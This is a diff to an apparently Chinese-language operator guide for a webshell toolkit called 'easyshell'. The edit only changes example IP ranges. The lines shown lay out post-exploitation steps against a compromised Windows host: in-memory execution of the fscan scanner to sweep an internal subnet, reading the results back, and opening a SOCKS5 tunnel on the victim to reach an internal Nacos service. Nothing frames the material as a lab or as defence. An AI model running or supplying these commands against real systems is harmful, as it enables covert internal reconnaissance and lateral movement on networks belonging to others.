@@ -44,7 +44,7 @@ easyshell_read_sensitive(result_id)
 ## Phase 3：fscan 扫描
 
 ```
-easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 192.168.1.0/24 -np -o C:/scan.txt")
+easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 10.0.0.0/24 -np -o C:/scan.txt")
 # 等 10–15 秒
 easyshell_read_file(uid, "C:/scan.txt")
 ```
@@ -56,7 +56,7 @@ easyshell_read_file(uid, "C:/scan.txt")
 ```
 easyshell_start_socks5(uid, port=1080, force=True)
 easyshell_tunnel_test(uid, 1080)
-easyshell_tunnel_curl(1080, "http://192.168.1.10:8848/nacos/")
+easyshell_tunnel_curl(1080, "http://10.0.0.10:8848/nacos/")
 easyshell_stop_socks5(uid, 1080)
 ```
 
